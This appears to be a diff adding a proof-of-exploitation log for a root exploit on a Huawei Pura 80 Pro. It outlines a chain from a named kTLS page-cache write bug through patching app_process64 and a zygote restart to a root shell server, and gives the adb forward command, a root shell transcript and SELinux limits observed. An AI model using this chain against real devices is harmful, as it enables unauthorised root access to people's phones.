@@ -1,0 +1,33 @@
+CVE ROOT PROOF — Huawei Pura 80 Pro (LMR-L29, EMUI15, kernel 5.10.43)
+Date: 2026-12-19, ~20:57 local
+Exploit: DirtyWrap (CVE-2026-145930) kTLS page-cache write -> patch
+/system/bin/app_process64 with payload v8 -> System Crasher triggers
+system_server OOM -> zygote restart re-execs patched app_process64 ->
+payload runs as uid 0 (domain zygote) -> forks setcon(untrusted_app)
+root shell server on abstract socket \0u466.
+
+Transport: adb forward tcp:39544 localabstract:u466
+(adbd domain is allowed `connectto untrusted_app`; shell domain is not —
+avc: denied { connectto } scontext=shell tcontext=untrusted_app)
+
+Live root shell transcript (over the tunnel):
+
+  BANNER: /system/bin/sh: can't find tty fd: No such device or address
+          /system/bin/sh: warning: won't have full job control
+          :/ #
+  $ id
+  uid=0(root) gid=0(root) groups=0(root),1065(reserved_disk),3009(readproc) context=u:r:untrusted_app:s0
+  $ echo EXIT=$?
+  EXIT=0
+
+Payload processes observed (ps -A -o PID,UID,STAT,NAME):
+  14673  0  S<   app_process64   (main hang loop, zygote domain)
+  14677  0  S<s  app_process64   (setsid'd root server, untrusted_app)
+  14678  0  S<s  app_process64   (setsid'd probe, untrusted_app)
+
+Notes:
+- root sh runs in untrusted_app domain: cannot exec /data/local/tmp/u466
+  (shell_data_file exec denied), cannot write /sdcard or /data/local/tmp,
+  cannot signal the zygote-domain hang process (kill: Permission denied).
+- /system is read-only (erofs): page-cache patch never persists to disk;
+  every reboot after a patched session booted back stock (0ca25e6a).
